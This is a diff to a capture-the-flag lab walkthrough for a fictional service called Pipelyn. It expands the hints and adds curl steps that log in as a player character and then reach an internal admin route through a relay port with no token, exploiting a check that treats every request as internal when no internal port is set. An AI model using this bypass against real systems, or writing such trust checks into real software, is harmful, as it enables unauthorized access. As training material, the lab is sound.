@@ -7,13 +7,13 @@
 These are the challenge's hints from CTFd, smallest first. Open one, try again, and only then open the next: everything after this section gives the solution away.
 
 ??? tip "Hint 1 (20 points in CTFd)"
-    Same image, different start arguments.
+    The relay's start settings are in `player/generated/cell-values.yaml`. It runs the API's image with `INTERNAL_PORT` set to `0`; read what the API does with that setting in `services/api/app/internal.py`.
 
 ??? tip "Hint 2 (50 points in CTFd)"
-    Read the check that decides whether a request is internal.
+    The API serves `/internal/v1` only to requests that arrive on its internal port (`on_internal_listener` in `services/api/app/internal.py`). With no internal port configured it treats every request as internal, and the relay is published directly.
 
 ??? tip "Hint 3 (100 points in CTFd)"
-    Don't go through the proxy.
+    Call the relay's own port, not Pipelyn's, without a token, and ask for `/internal/v1/support/admissions?tenant=hoppa`.
 
 <dl class="finding">
 <dt>Finding</dt><dd>F5</dd>
@@ -73,14 +73,26 @@ router = APIRouter(prefix="/internal/v1", tags=["internal"], dependencies=[Depen
 
 ## Normal behaviour
 
-Sign in as Mila (see [Welcome](00-welcome.md)):
+### Sign in as Mila
+
+Take Mila's password from her notes ([Welcome](00-welcome.md)) and trade it for a session token.
+The next commands send that token along:
 
 ```bash
 PIPELYN=http://pipelyn.localhost:8080
 MILA_PASSWORD=$(sed -n 's/^- Password: //p' player/generated/notes-mila.md)
 MILA=$(curl -s "$PIPELYN/api/v1/auth/login" -H 'Content-Type: application/json' \
   -d "{\"email\": \"mila@hoppa.ctf\", \"password\": \"$MILA_PASSWORD\"}" | jq -r .token)
+echo "token: ${MILA:0:16}..."
 ```
+
+```text
+token: eyJhbGciOiJIUzI1...
+```
+
+If it says `null`, the password did not arrive: run the commands in the lab's folder.
+
+### Ask Pipelyn for the internal API
 
 Through the proxy, the internal API does not exist:
 
@@ -95,6 +107,8 @@ curl -s "$PIPELYN/internal/v1/support/admissions?tenant=hoppa"; echo
 That is the proxy's own 404: it only forwards `/api`, `/public` and the GUI. And even inside the
 cell, the API's public listener answers `/internal` with a 404 of its own; only the internal
 listener on the control network serves it.
+
+### Call the relay
 
 The relay is on its own port. It serves the same API, for the agents:
 
@@ -111,7 +125,9 @@ marketing
 
 ## Exploit
 
-Ask the relay for the internal route, without a token:
+### Ask the relay for the internal API
+
+The same route, now on the relay's port and without a token:
 
 ```bash
 curl -s "$RELAY/internal/v1/support/admissions?tenant=hoppa" | jq .
